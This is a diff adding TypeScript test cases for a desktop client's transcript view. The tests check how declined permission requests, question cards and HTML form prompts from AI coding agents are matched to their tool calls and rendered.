@@ -25,6 +25,7 @@ import type {
   EventBatch,
   GhostEvent,
   HistoryPage,
+  ToolStatus,
 } from "../../desktop/src/bindings.ts";
 import type {
   Entry,
@@ -78,6 +79,8 @@ const memory = await import(desktop("chat/memoryContext"));
 const format = await import(desktop("format"));
 const working = await import(desktop("chat/working"));
 const toolWords = await import(desktop("chat/toolWords"));
+const requests = await import(desktop("chat/asked"));
+const { REQUESTS } = await import("../../desktop/src/dev/requests.ts");
 const toolDetails = await import(desktop("chat/toolDetails"));
 const workFold = await import(desktop("chat/workFold"));
 const present = await import(desktop("chat/present"));
@@ -885,6 +888,718 @@ function transcriptTestCases(): void {
         ["t1", ev.questionResolved("q", null, "agent")],
         [null, ev.permissionResolved("unknown", null)],
       ]),
+    ),
+  );
+
+  const at = (path: string) => [{ path, line: null }];
+  /** A turn whose edit is asked about once for each `[option, by]` that answers, and ends as `status`. */
+  const asking = (status: string, ...answers: (readonly [option: string | null, by?: string])[]) =>
+    numbered(
+      [
+        ev.turnStarted("t1"),
+        ev.user("t1.u", "Fix it"),
+        ev.toolCall("edit", { kind: "edit", title: "Edit a.ts", locations: at("a.ts") }),
+        ...answers.flatMap(([option, by], index) => [
+          { ...ev.permission(`ask-${index}`), tool_call_id: "edit" },
+          ev.permissionResolved(`ask-${index}`, option, by),
+        ]),
+        ev.toolUpdate("edit", { status }),
+        ev.message("m", "Done."),
+        ev.turnEnded("t1"),
+      ].map((event) => ["t1", event]),
+    );
+  const DECLINED = "transcript.test.ts: says that a call was declined where the person refused it";
+  transcriptCase(
+    "scenario/refused-then-failed",
+    `${DECLINED}, and its file did not change`,
+    built(asking("failed", ["reject"])),
+  );
+  transcriptCase(
+    "scenario/dismissed-then-failed",
+    `${DECLINED}: to dismiss what was asked is to refuse it`,
+    built(asking("failed", [null])),
+  );
+  transcriptCase(
+    "scenario/refused-then-allowed",
+    `${DECLINED}: of several answers, the last one says so`,
+    [
+      ...built(asking("failed", ["reject"], ["allow"])),
+      ...built(asking("failed", ["reject"], ["allow", "auto"])),
+      ...built(asking("failed", ["reject"], [null, "turn"])),
+      ...built(asking("failed", ["allow"], ["reject"])),
+      ...built(asking("failed", ["allow"])),
+    ],
+  );
+  transcriptCase(
+    "scenario/refused-by-others",
+    `${DECLINED}, not where the policy did, the agent withdrew it, its turn ended or no such answer was offered`,
+    [
+      ...built(asking("failed", ["reject", "auto"])),
+      ...built(asking("failed", [null, "auto"])),
+      ...built(asking("failed", [null, "agent"])),
+      ...built(asking("failed", [null, "turn"])),
+      ...built(asking("failed", ["reject", "system"])),
+      ...built(asking("failed", ["not offered"])),
+    ],
+  );
+  transcriptCase(
+    "scenario/refused-and-done",
+    `${DECLINED}, not of one that was done without it or never ended`,
+    [...built(asking("completed", ["reject"])), ...built(asking("in_progress", ["reject"]))],
+  );
+  // The call it was asked for, in the same turn: another's, nobody's and an earlier turn's are not
+  // meant, and two ids are one by their characters only. A request that still waits says nothing.
+  const asked = (request: string, call: string | null) => ({
+    ...ev.permission(request),
+    tool_call_id: call,
+  });
+  transcriptCase("scenario/refused-another-call", `${DECLINED}, and of no other call`, [
+    ...built(
+      numbered(
+        [
+          ev.turnStarted("t1"),
+          ev.toolCall("caf\u00e9", { kind: "execute", title: "Run a", status: "failed" }),
+          ev.toolCall("cafe\u0301", { kind: "execute", title: "Run b", status: "failed" }),
+          ev.toolCall("late", { kind: "edit", title: "Edit a.ts", locations: at("a.ts") }),
+          asked("a", "cafe\u0301"),
+          ev.permissionResolved("a", "reject"),
+          asked("b", null),
+          ev.permissionResolved("b", "reject"),
+          asked("c", "cafe\u0301"),
+          asked("d", "late"),
+          ev.turnEnded("t1"),
+          ev.turnStarted("t2"),
+          ev.permissionResolved("d", "reject"),
+          asked("e", "caf\u00e9"),
+          ev.permissionResolved("e", null),
+          ev.toolCall("next", { kind: "edit", title: "Edit b.ts", status: "failed" }),
+        ].map((event) => [null, event]),
+      ),
+    ),
+    // Its call fails after the turn has ended, and is declined there.
+    { op: "apply", entries: numbered([[null, ev.toolUpdate("late", { status: "failed" })]], 16) },
+    { op: "check", compact: true },
+  ]);
+
+  // A call that has a card of its own is no step: while it runs, and once its card stands beside it.
+  const CARDED = "transcript.test.ts: draws no step for a call that has a card of its own";
+  const asks = (id: string, ...about: unknown[]) =>
+    ev.toolCall(id, {
+      tool_name: "AskUserQuestion",
+      title: "Ask",
+      raw_input: about.length > 0 ? { questions: about.map((question) => ({ question })) } : null,
+    });
+  const card = (id: string, ...about: string[]) =>
+    ({
+      ...ev.question(id),
+      prompt: {
+        type: "questions",
+        message: "Claude needs your input",
+        questions: about.map((question, at) => ({
+          id: `q${at}`,
+          header: "",
+          question,
+          options: [],
+          multi_select: false,
+          allow_free_text: true,
+        })),
+      },
+    }) as GhostEvent;
+  const plans = (id: string) => ev.toolCall(id, { tool_name: "ExitPlanMode", title: "Plan" });
+  const done = (id: string) => ev.toolUpdate(id, { status: "completed" });
+  const failed = (id: string) => ev.toolUpdate(id, { status: "failed" });
+  const shut = (id: string) => ev.questionResolved(id, null);
+  const yes = (id: string) => ev.questionResolved(id, { type: "questions", answers: [] });
+  const steps = (...events: GhostEvent[]) =>
+    built(numbered([ev.turnStarted("t1"), ...events].map((event) => ["t1", event])));
+  /** A call whose input was too long to keep: how its JSON begins. */
+  const begun = (id: string, preview: unknown, tool_name = "ask") =>
+    ev.toolCall(id, {
+      tool_name,
+      title: "Ask",
+      raw_input: { _auracode_truncated: true, bytes: 40_000, preview },
+    } as Record<string, unknown>);
+  const lengthy = (id: string, preview: string) => begun(id, preview, "AskUserQuestion");
+  const WHICH = '{"questions":[{"question":"Which?","options":[';
+  const long = `Which of these? ${"\u00e9".repeat(1100)}`;
+  const cut = card("q", `${long.slice(0, 1000)}\u2026`);
+  transcriptCase("scenario/carded-question", `${CARDED}: on its way, there, and answered`, [
+    ...steps(asks("a")),
+    ...steps(asks("a", "Which?"), card("q", "Which?")),
+    ...steps(asks("a", "Which?"), card("q", "Which?"), done("a")),
+    ...steps(
+      asks("a", "Which?"),
+      card("q", "Which?"),
+      done("a"),
+      ev.message("m", "Fine."),
+      ev.turnEnded("t1"),
+    ),
+    ...steps(asks("a", "Which?"), card("q", "Which?"), ev.turnEnded("t1", "cancelled")),
+    // One whose input is not here, and one whose input was too long to keep, which says how it begins.
+    ...steps(asks("a"), card("q", "Which?"), done("a")),
+    ...steps(asks("b"), lengthy("a", WHICH), card("q", "Which?"), done("a"), done("b")),
+    // It is as sure of its card as one that was kept whole, wherever its words stand in it.
+    ...['"Which" one?', "Caf\u00e9 \\ \n\u{1f600}?", ""].flatMap((words) =>
+      [words, "Why?"].flatMap((first) =>
+        steps(
+          ...[asks("a", words), failed("a")],
+          lengthy(
+            "b",
+            `{"questions":[{"header":"question","question":${JSON.stringify(first)},"opt`,
+          ),
+          ...[card("q", words), shut("q"), failed("b")],
+        ),
+      ),
+    ),
+    // It comes after a card that has its call, and gets the next.
+    ...[[], [card("q2", "Which?")]].flatMap((then) =>
+      steps(
+        ...[asks("b", "Where?"), card("q1", "Where?"), done("b"), lengthy("a", WHICH)],
+        ...[...then, done("a")],
+      ),
+    ),
+    // Claude's call comes before its card, whatever it holds.
+    ...steps(lengthy("a", '{"html":"<b>Which?</b>'), card("q", "Which?"), done("a")),
+    // Its first question can be what was too long: its beginning tells then, or nothing does. What an agent
+    // writes there itself need not be JSON.
+    ...[
+      '{"questions":[{"question":"\\q","',
+      '{"questions":[{"question":"\n","',
+      '{"questions":[{"question":"\\u12","',
+      `{"questions":[{"question":"Which?\\n${"\u00e9".repeat(400)}`,
+      '{"questions":[{"question":"Which?\\"',
+      '{"questions":[{"question":"Which?\\',
+      '{"questions":[{"question":',
+      '{"questions":[{"question":null,"options":[',
+      '{"questions":[{"question":null},{"question":"Which?"}',
+      '{"questions":[{"question": "Why?","options":[',
+      '{"questions":[{"header":"\\"question\\":\\"Why?\\"","options":[',
+      '{"questions":[{"question":"Why?"},{"question":"Which?"}',
+    ].flatMap((preview) => [
+      ...steps(
+        ...[asks("b"), lengthy("a", preview), card("q", `Which?\n${"\u00e9".repeat(900)}`)],
+        ...[done("a"), done("b")],
+      ),
+      ...steps(lengthy("a", preview), card("q", "Why?"), done("a")),
+    ]),
+    // One the core cut for its card, among others that begin otherwise or say just that.
+    ...[[], [shut("q")], [yes("q")]].flatMap((over) =>
+      steps(
+        ...[asks("a", "Which of these?"), asks("c", "Which\u2026"), asks("d", "Where?")],
+        ...[asks("b", long), asks("e", `${long.slice(0, 999)}?`)],
+        cut,
+        ...over,
+        ...["a", "b", "c", "d", "e"].map(failed),
+      ),
+    ),
+    ...steps(asks("a", long), asks("b", `${long}!`), cut, done("a"), done("b")),
+    ...steps(asks("a", [long]), asks("b"), cut, done("a"), done("b")),
+    ...steps(
+      asks("a", "Go on\u2026"),
+      asks("b", "Go on with this?"),
+      card("q", "Go on\u2026"),
+      done("b"),
+    ),
+    // Nothing came before the cut, so anything may have.
+    ...steps(asks("a", "Which?"), asks("b"), card("q", "\u2026"), done("a"), done("b")),
+    // Not cut: another question that only begins like it.
+    ...steps(asks("a", "Which one?"), card("q", "Which"), done("a")),
+  ]);
+  const PLANNED =
+    "transcript.test.ts: draws no step for the plan it shows, and one for any other call";
+  transcriptCase("scenario/carded-plan", PLANNED, [
+    ...steps(plans("p")),
+    ...steps(plans("p"), asked("ask", "p"), done("p")),
+    ...steps(
+      plans("p"),
+      asked("ask", "p"),
+      ev.permissionResolved("ask", "reject"),
+      ev.toolUpdate("p", { status: "failed" }),
+    ),
+    ...steps(plans("p"), asked("ask", "another"), done("p")),
+    // What it did for itself before: the tool looked up, the plan written.
+    ...steps(
+      ev.toolCall("s", { kind: "search", tool_name: "ToolSearch", status: "completed" }),
+      ev.toolCall("w", {
+        kind: "edit",
+        tool_name: "Write",
+        status: "completed",
+        title: "Write the plan",
+        locations: at("/Users/me/accounts/work/plans/a-quiet-owl.md"),
+      }),
+      plans("p"),
+      asked("ask", "p"),
+    ),
+    ...steps(plans("cafe\u0301"), asked("ask", "caf\u00e9"), done("cafe\u0301")),
+  ]);
+  transcriptCase(
+    "scenario/carded-in-order",
+    `${CARDED}: a question's is the call that asks the same, and one that ended without a card is a step`,
+    [
+      // Two at once each have theirs, also while only the first has come.
+      ...[[], [card("q2", "When?")]].flatMap((second) =>
+        steps(
+          asks("a", "Which?", "Where?"),
+          asks("b", "When?"),
+          card("q1", "Which?", "Where?"),
+          ...second,
+          done("a"),
+          done("b"),
+        ),
+      ),
+      // In the same words, and with no input to tell them by.
+      ...[["Which?"], []].flatMap((about) =>
+        [[], [card("q2", "Which?")]].flatMap((second) =>
+          steps(
+            asks("a", ...about),
+            asks("b", ...about),
+            card("q1", "Which?"),
+            ...second,
+            done("a"),
+            done("b"),
+          ),
+        ),
+      ),
+      // The one without an input is taken only where none asks the same.
+      ...steps(asks("a", "Which?"), asks("b"), card("q", "Which?"), done("a"), done("b")),
+      ...steps(asks("a", "Why?"), asks("b"), card("q", "Which?"), done("a"), done("b")),
+      // Claude asks again in the same words where its first try was refused.
+      ...steps(asks("a", "Which?"), failed("a")),
+      ...steps(
+        asks("a", "Which?"),
+        failed("a"),
+        asks("b", "Which?"),
+        card("q", "Which?"),
+        done("b"),
+      ),
+      ...steps(asks("a"), done("a")),
+      ...steps(card("q", "Which?"), asks("a", "Which?"), done("a")),
+      // One that failed had its card only where that was closed without an answer.
+      ...[[], [yes("q")], [shut("q")]].flatMap((over) => [
+        ...steps(asks("a", "Which?"), card("q", "Which?"), ...over, failed("a")),
+        ...steps(
+          ...[asks("a", "Which?"), failed("a"), asks("b", "Which?"), card("q", "Which?")],
+          ...[...over, failed("b")],
+        ),
+        ...steps(
+          ...[asks("a", "Which?"), card("q", "Which?"), ...over, failed("a"), asks("b", "Which?")],
+          ...[card("q2", "Which?"), done("b")],
+        ),
+      ]),
+      // The call before a card has it, and one that comes after it waits for its own.
+      ...steps(
+        ...[asks("a", "Which?"), card("q", "Which?"), asks("b", "Which?"), done("a"), done("b")],
+      ),
+      ...steps(
+        ...[card("q1", "Which?"), asks("a", "Which?"), card("q2", "Which?"), asks("b", "Which?")],
+        ...[done("a"), done("b")],
+      ),
+      ...steps(card("q1", "Which?"), card("q2", "Which?"), asks("a"), asks("b"), done("a")),
+      // What is asked again in the same words has yet to get its own.
+      ...steps(
+        ...[asks("a", "Which?"), card("q", "Which?"), done("a"), asks("b", "Which?"), done("b")],
+      ),
+      // What a server asks, or a question about something else, is no card of a call's.
+      ...[asks("a", "Which?"), asks("a")].flatMap((call) => [
+        ...steps(call, failed("a"), ev.question("form")),
+        ...steps(call, failed("a"), card("q", "Why?")),
+        ...steps(call, failed("a"), card("q")),
+      ]),
+      // The same to the eye and not the same.
+      ...steps(asks("a", "Caf\u00e9?"), card("q", "Cafe\u0301?"), done("a")),
+      // What is no question of Claude's: nothing in it, and something else than words.
+      ...[{}, { questions: [] }, { questions: "Which?" }, { questions: [null] }, []].flatMap(
+        (raw_input) =>
+          steps(
+            ev.toolCall("a", { tool_name: "AskUserQuestion", title: "Ask", raw_input }),
+            card("q", "Which?"),
+            done("a"),
+          ),
+      ),
+      ...[null, "", 0, false, ["Which?"]].flatMap((question) =>
+        ["Which?", ""].flatMap((about) => steps(asks("a", question), card("q", about), done("a"))),
+      ),
+      ...steps(plans("p"), done("p")),
+      ...steps(plans("p"), card("q", "Which?"), done("p")),
+      ...steps(ev.toolCall("run"), asked("ask", "run"), done("run")),
+      ...steps(
+        ev.toolCall("run", { tool_name: "askuserquestion" }),
+        card("q", "Which?"),
+        done("run"),
+      ),
+    ],
+  );
+
+  // Oh My Pi's call holds its form as a page, and it asks before it says the call.
+  const PAGED =
+    "transcript.test.ts: knows Oh My Pi's call to ask by the page of its form, which it says after its card";
+  const page = (words: string) => `<form><fieldset><legend>${words}</legend></fieldset></form>`;
+  const theirs = (id: string, raw_input: unknown, tool_name = "ask") =>
+    ev.toolCall(id, { tool_name, title: "Ask", raw_input } as Record<string, unknown>);
+  const own = (id: string, html = page("Which?")) => theirs(id, { html });
+  const prompted = (prompt: Record<string, unknown>) =>
+    ({ ...ev.question("q"), prompt }) as GhostEvent;
+  const form = (source: string | null, ...labels: string[]) =>
+    prompted({
+      type: "form",
+      message: "Fill in the form",
+      source,
+      fields: labels.map((label, at) => ({
+        id: `f${at}`,
+        label,
+        description: null,
+        required: false,
+        kind: { type: "boolean", default: null },
+      })),
+    });
+  const line = (message: string) => prompted({ type: "input", message, placeholder: null });
+  transcriptCase("scenario/carded-page", `${PAGED}: whose card it is`, [
+    ...steps(own("a")),
+    // On its way, done, or cancelled, and with its card on either side.
+    ...[card("q", "Which?"), line("Which?"), form(null, "Which?", "Where?"), form(null)].flatMap(
+      (its) => [
+        ...steps(its, own("a")),
+        ...steps(its, own("a"), done("a")),
+        ...steps(own("a"), its, failed("a")),
+        // A form it refused itself ends well and had no card: the next card is not its.
+        ...[[], [done("a")], [shut("q"), failed("a")]].flatMap((over) =>
+          steps(own("b"), done("b"), its, own("a"), ...over),
+        ),
+      ],
+    ),
+    // What is not of its form stands beside it: a server's, a yes or no, its plan, an extension's.
+    ...[
+      form("deploy", "Which?"),
+      form("", "Which?"),
+      form(null, "Where?", "Which?"),
+      card("q", "Plan: add a cache"),
+      line("Name the release"),
+      prompted({ type: "confirm", message: "Which?" }),
+      prompted({ type: "select", message: "Which?", options: ["This", "That"] }),
+      prompted({ type: "link", message: "Which?", source: null, url: "https://example.com/" }),
+      prompted({ type: "notify", message: "Which?" }),
+      prompted({ type: "later", message: "Which?" }),
+    ].flatMap((other) => [
+      ...steps(other, own("a"), done("a")),
+      ...steps(own("a"), failed("a"), other),
+    ]),
+    // One that Ghost could not show stays a step, and the next one has the card: while it waits, once it
+    // is answered, and where it was closed.
+    ...[
+      own("a"),
+      begun("a", '{"html":"<style>'),
+      theirs("a", { questions: [{ question: "Which?" }] }),
+    ].flatMap((first) =>
+      [
+        [],
+        [own("b"), done("b")],
+        [yes("q")],
+        [yes("q"), own("b"), done("b")],
+        [shut("q"), own("b"), failed("b")],
+      ].flatMap((then) => steps(first, failed("a"), card("q", "Which?"), ...then)),
+    ),
+    ...[[], [yes("q")], [shut("q")]].flatMap((over) =>
+      steps(card("q", "Which?"), ...over, own("a"), failed("a")),
+    ),
+    // A call has one card, also one whose page nobody can read.
+    ...steps(
+      ...[begun("x", '{"html":"<style>'), card("q1", "Which?"), own("a"), card("q2", "Which?")],
+      ...[done("a"), done("x")],
+    ),
+    ...[[], [card("q2", "Which?")]].flatMap((second) =>
+      steps(
+        ...[card("q1", "Which?"), own("a"), done("a"), ...second],
+        ...[begun("x", '{"html":"<style>'), done("x")],
+      ),
+    ),
+    ...steps(
+      ...[card("q1", "Where?"), card("q2", "When?"), own("a", page("Where?"))],
+      ...[own("b", page("When?")), done("a"), done("b")],
+    ),
+    // A page's call has the card before it, whatever else could have it.
+    ...steps(own("a"), card("q", "Which?"), own("b"), done("a"), done("b")),
+    ...steps(asks("a", "Which?"), card("q", "Which?"), own("b"), done("a"), done("b")),
+    ...steps(own("a"), card("q", "Which?"), asks("b", "Which?"), done("a"), done("b")),
+    // The card that fits best, and of two that fit alike the newer one.
+    ...steps(
+      ...[card("q1", "Which?"), card("q2", "Why?"), own("a", page("Which? Why?")), own("b")],
+      ...[done("a"), done("b")],
+    ),
+    ...steps(
+      ...[card("q1", "Which?"), card("q2", "Which\u2026"), asks("a", "Which?")],
+      ...[asks("b", "Which other?"), done("a"), done("b")],
+    ),
+    ...steps(
+      ...[card("q1", "Which?"), card("q2", "Why?"), asks("a"), asks("b", "Which?")],
+      ...[done("a"), done("b")],
+    ),
+    // The call that fits best, also where another one is newer or a request names one of them.
+    ...steps(own("a"), begun("b", '{"html":"<style>'), line("Which?"), done("a"), done("b")),
+    ...steps(begun("a", '{"html":"<p>Which'), own("b", ""), line("Which?"), done("a"), done("b")),
+    ...steps(asks("a", "Which?"), own("b"), line("Which?"), done("a"), done("b")),
+    ...steps(
+      ...[asks("b", "Which?"), asks("a", "Which?"), asked("ask", "a"), card("q", "Which?")],
+      ...[done("a"), done("b")],
+    ),
+    // Before version 19 it was a list of questions, which say themselves which they are.
+    ...["Which?", "Why?", null].flatMap((question) =>
+      steps(card("q", "Which?"), theirs("a", { questions: [{ id: "db", question }] }), done("a")),
+    ),
+    ...steps(card("q"), theirs("a", { questions: [] }), done("a")),
+    // It may have said it before its card, also where the list was too long to keep.
+    ...[theirs("a", { questions: [{ id: "db", question: "Which?" }] }), begun("a", WHICH)].flatMap(
+      (call) =>
+        ["Which?", "Why?"].flatMap((words) => [
+          ...steps(call, card("q", words), done("a")),
+          ...steps(card("q", words), call, done("a")),
+        ]),
+    ),
+    // A long page is only its beginning: another card's words may stand further down.
+    ...[`{"html":"${page("Which?")}`, '{"html":"<style>p { color: red }', '{"questions":['].flatMap(
+      (preview) => steps(card("q", "Which?"), begun("a", preview), done("a")),
+    ),
+    // Anybody may call a tool "ask": that is a step like any other, and beside its request.
+    ...[
+      theirs("a", { question: "Which?" }),
+      theirs("a", null),
+      theirs("a", "<b>Which?</b>"),
+      theirs("a", { html: 3, questions: "Which?" }),
+      theirs("a", { preview: '{"html":"<b>Which?</b>' }),
+      theirs("a", { _auracode_truncated: 1, preview: '{"html":"<b>Which?</b>' }),
+      theirs("a", { _auracode_truncated: true, html: "<b>Which?</b>" }),
+      begun("a", '{"text":"<b>Which?</b>'),
+      begun("a", ' {"html":"<b>Which?</b>'),
+      begun("a", null),
+      theirs("a", { html: page("Which?") }, "Ask"),
+    ].flatMap((call) => [
+      ...steps(call),
+      ...steps(call, asked("p", "a"), done("a")),
+      ...steps(card("q", "Which?"), call, done("a")),
+    ]),
+    // Only what the core cut says so: this is the whole of one.
+    ...steps(theirs("a", { _auracode_truncated: "yes", html: page("Which?") }), done("a")),
+    ...steps(card("q", "Which?"), own("a", '"question":"Why?" Which?'), done("a")),
+  ]);
+
+  // It says all the calls of a message at once and runs them in turn, so an ask that is not the first of its
+  // message stands before its card. What it returns tells what became of its form.
+  const TURNS =
+    "transcript.test.ts: knows Oh My Pi's call to ask where other calls of its message come first";
+  const field = (id: string, message = "Which?") =>
+    ({ ...ev.question(id), prompt: { type: "input", message, placeholder: null } }) as GhostEvent;
+  const read = ev.toolCall("read", { tool_name: "read", title: "Read", raw_input: { path: "a" } });
+  const says = (id: string, status: ToolStatus, ...texts: string[]) =>
+    ev.toolUpdate(id, {
+      status,
+      content: texts.map((text) => ({ type: "text", text, truncated: null })),
+    });
+  const gave = (id: string) => says(id, "completed", 'User answers:\n{\n  "db": "pg"\n}');
+  const cancelled = (id: string) => says(id, "failed", "Ask tool was cancelled by the user");
+  const left = (id: string) => says(id, "failed", "Ask interrupted by message");
+  const refusals = [
+    (id: string) => says(id, "completed", "Error: the form names {db} twice."),
+    (id: string) => says(id, "failed", "ACP client failed the formDialog elicitation"),
+  ];
+  const cutPage = (id: string) => begun(id, '{"html":"<style>');
+  transcriptCase("scenario/carded-in-turn", TURNS, [
+    ...[own, cutPage].flatMap((its) => {
+      const waits = [read, its("a"), done("read"), field("q")];
+      const two = [field("q1"), its("a"), its("b"), yes("q1"), gave("a"), field("q2")];
+      return [
+        // While its card waits, while it runs on, and when it is over.
+        ...steps(...waits),
+        ...steps(...waits, yes("q")),
+        ...[
+          [yes("q"), gave("a")],
+          [shut("q"), cancelled("a")],
+          [shut("q"), left("a")],
+        ].flatMap((over) => [
+          ...steps(...waits, ...over),
+          // What it asks next, and may not, takes no card, nor does it while it runs.
+          ...steps(...waits, ...over, its("b")),
+          ...refusals.flatMap((refused) => steps(...waits, ...over, its("b"), refused("b"))),
+        ]),
+        // The first of two asks before its call, the second after.
+        ...steps(...two),
+        ...steps(...two, yes("q2"), gave("b")),
+        // Dismissed, and asked once more in the same words: each stands with its own card.
+        ...steps(
+          ...[field("q1"), shut("q1"), its("a"), cancelled("a")],
+          ...[field("q2"), yes("q2"), its("b"), gave("b")],
+        ),
+        ...refusals.flatMap((refused) => [
+          // One that was refused, and the next has its card, also while its own call is still to come.
+          ...[[], [yes("q")], [shut("q")]].flatMap((over) =>
+            steps(its("a"), refused("a"), field("q"), ...over),
+          ),
+          // Refused first of its message, with one after it that is shown.
+          ...[[], [yes("q"), gave("b")]].flatMap((over) =>
+            steps(its("a"), its("b"), refused("a"), field("q"), ...over),
+          ),
+          // And one that was refused after a card of something else.
+          ...steps(field("q", "Approve the plan?"), yes("q"), its("a"), refused("a")),
+        ]),
+        // None is over while its card waits, and none runs on once that has its answer.
+        ...steps(its("a"), its("b"), field("q"), gave("a")),
+        ...steps(its("a"), gave("a"), field("q")),
+        ...steps(its("a"), its("b"), gave("b"), field("q"), yes("q")),
+        ...steps(field("q1"), field("q2"), yes("q1"), its("a")),
+      ];
+    }),
+    // Two that ask of one message each have their own.
+    ...[[], [field("q2", "Where?")]].flatMap((second) =>
+      steps(
+        ...[read, own("a"), own("b", page("Where?")), field("q1"), yes("q1"), gave("a")],
+        ...second,
+      ),
+    ),
+    // It may say all this in other words one day: its page tells then, as far as it can. Where that was cut,
+    // JSON from the start of a line, or what says that it was closed, tells of a form, in what it says first.
+    ...steps(field("q"), yes("q"), own("a"), says("a", "completed", "Postgres")),
+    ...[
+      [],
+      [""],
+      ["Postgres"],
+      ["{"],
+      ["one {"],
+      [" {"],
+      ["one\r{"],
+      ["one\u2028{"],
+      ["one\u0085{"],
+      ["Cancelled"],
+      ["it was cancelled"],
+      ["Interrupted"],
+      ["uninterrupted"],
+      ["Postgres", "{"],
+    ].flatMap((texts) =>
+      steps(field("q"), yes("q"), cutPage("a"), says("a", "completed", ...texts)),
+    ),
+    ...steps(
+      ...[field("q"), yes("q"), cutPage("a")],
+      ev.toolUpdate("a", {
+        status: "completed",
+        content: [{ type: "terminal", output: "Postgres", exit_code: 0, truncated: null }],
+      }),
+    ),
+    // A list of questions, and Claude's call, say nothing of a form.
+    ...[theirs("a", { questions: [{ id: "db", question: "Which?" }] }), begun("a", WHICH)].flatMap(
+      (call) => steps(call, field("q"), yes("q"), says("a", "completed", "Postgres")),
+    ),
+    ...steps(lengthy("a", '{"html":"<style>'), field("q"), yes("q"), says("a", "completed", "No")),
+  ]);
+
+  // Each of these in a turn of its own: what a page says, and how a card begins.
+  const written: readonly (readonly [page: string, card: string])[] = [
+    [page("Tom &amp; Jerry&rsquo;s <b>first</b>\n  house?"), "Tom & Jerry\u2019s first house?"],
+    [page("Which one?"), "Which one?\n\nThe one you have now."],
+    [page("Which one?"), "- - -\nWhich one?"],
+    [page("Which one?"), "Which\r\ntwo?"],
+    [page('<input name="db_name">'), "db name"],
+    [page("Which one?"), "Which two?"],
+    [page("Which one?"), "- - -\nWhich two?"],
+    [page("Version 2?"), "Version 3?"],
+    // Nothing to know it by.
+    ...["?!", "", "\n"].map((words) => [page("Which one?"), words] as const),
+    ...["", "Which?"].map((words) => ["", words] as const),
+    // Letters and digits of every kind, by their numbers, and what is neither.
+    ["<i>Caf<b>\u00e9", "Caf\u00e9?"],
+    ["<i>Caf<b>\u00e9", "Cafe\u0301?"],
+    ["<i>Caf<b>e\u0301", "Caf\u00e9?"],
+    ["<i>Caf<b>e\u0301", "Cafe?"],
+    ["Caf&eacute;", "Caf\u00e9?"],
+    // What a page writes by a name or a number is told by the letters around it.
+    ["Wof&uuml;r? Gr&#246;&szlig;e?", "Wof\u00fcr? Gr\u00f6\u00dfe?"],
+    ["Wof&uuml;r?", "Wof\u00fcr denn?"],
+    ["Wofr?", "Wof\u00fcr?"],
+    ["The DB&nbsp;now?", "DB\u306f\u4f55\u3067\u3059\u304b"],
+    ["<b title='&uuml;'>ab", "\u00e9a\u00e9b\u00e9"],
+    ...["\u00e9a", "\u00e9ab", "a\u00e9\u00e8", "\u{1d4b3}ab", "\u{1d4b3}abc", "\u00e9"].map(
+      (words) => ["a&uuml;b&amp;c", words] as const,
+    ),
+    ['<input name="gr&ouml;sse">', "Gr\u00f6sse"],
+    ['<input name="gr&ouml;sse">', "gr\u00f6 ouml sse"],
+    ["x<b>a\u0142b&amp;", "a\u0144b"],
+    // The numbers of a list are nowhere in its page.
+    ["<ol><li>Open the door</li><li>Count</li></ol>", "1. Open the door\n2. Count"],
+    ...[
+      "1) Open",
+      " \u00a012.\tOpen",
+      "1.Open",
+      "1 Open",
+      "1.\u0085Open",
+      "1.. Open",
+      "\u0661. Open",
+      "-1. Open",
+      "1. 2. Open",
+      "1. \nOpen",
+      "1.",
+      "1.\r\nOpen",
+      "1. Close",
+    ].map((words) => ["<li>Open", words] as const),
+    ["1. Open", "1. Open"],
+    // A list to choose from within the sentence that asks, and a field to write in.
+    ["Deploy to <select><option>Staging</option></select> now?", "Deploy to now?"],
+    ...[
+      "a<SELECT id=x>1</select>b<Select>2</SELECT>c",
+      "a<textarea>1</textarea>b<select>2</select>c",
+      "a<select>1</textarea>2</select>bc",
+      "a<select\n>1</select>bc",
+      "a<select\u00e9>1</select>bc",
+      "a<select>1<select>2</select>bc",
+      "a<select>1</select>bc</select>2",
+      "a<select>1</select >bc",
+      "a<selected>1</select>bc",
+      "a<select2>1</select>bc",
+      "a< select>1</select>bc",
+      "a<\u017felect>1</\u017felect>bc",
+      "a<select>1bc",
+      "a<select",
+      "a<button>1</button>bc",
+    ].map((html) => [html, "abc"] as const),
+    ["a<select>1</select>b", "a1b"],
+    ["\u{1d4b3}<b>\u{1d4b4}", "\u{1d4b3} \u{1d4b4}"],
+    ["\u01c5<b>\u02b0<b>\u00aa<b>\u6f22", "\u01c5 \u02b0 \u00aa \u6f22"],
+    ["\u0662<b>\u2167<b>\u00b2", "\u0662 \u2167 \u00b2"],
+    ...["\u01c5", "\u02b0", "\u00aa", "\u6f22", "\u0662", "\u2167", "\u00b2", "\u{1d4b3}"].map(
+      (words) => ["<b>Which?", words] as const,
+    ),
+    ["1\u20e3<b>a\u0903b\ue000_\u200d\u{1f600}c", "1abc"],
+    // Where a tag ends, and what is none.
+    ["a<i\n>b", "ab"],
+    ["a<i<b>c", "ac"],
+    ['a<i title="1 > 0">b', "a0b"],
+    ["a<i>b < c", "ab < c"],
+    ["a<i>b > c <", "ab > c <"],
+    ["<", "Which?"],
+    // The same of a name or a number for a character.
+    ...["a&amp;b", "a&#39;b", "a&#x27;b", "a&b_1;b", "a&am<i>p;b", "a&nbsp;&nbsp;b"].map(
+      (html) => [html, "ab"] as const,
+    ),
+    ...[
+      "a<i>& b;c",
+      "a<i>&b c;",
+      "a<i>&#b#c;",
+      "a<i>&b<i>&c",
+      "a<i>&b<i>;&c",
+      "a<i>;&;&#;bc&#",
+    ].map((html) => [html, "abc"] as const),
+    ["a<i>&\u00e9;b", "a\u00e9b"],
+  ];
+  transcriptCase(
+    "scenario/carded-words",
+    `${PAGED}: how a page writes its words`,
+    built(
+      numbered(
+        written.flatMap(([html, words], at) =>
+          [
+            ev.turnStarted(`t${at}`),
+            card(`q${at}`, words),
+            own(`a${at}`, html),
+            done(`a${at}`),
+            ev.turnEnded(`t${at}`),
+          ].map((event) => [`t${at}`, event] as const),
+        ),
+      ),
     ),
   );
 
@@ -2483,10 +3198,27 @@ function transcriptCalls(): void {
       }
     }
   }
+  // What became of a request: by who closed it and the kind of the answer, whatever it is called.
+  const offered = [
+    ...["allow_once", "allow_always", "reject_once", "reject_always", "other", "allow_later"].map(
+      (kind) => ({ option_id: `it-${kind}`, kind, label: "Go" }),
+    ),
+    // Two of one name: the first is meant. Two that only look alike are two.
+    { option_id: "it-allow_once", kind: "reject_once", label: "Go" },
+    { option_id: "caf\u00e9", kind: "allow_once", label: "Go" },
+    { option_id: "cafe\u0301", kind: "reject_once", label: "Go" },
+  ];
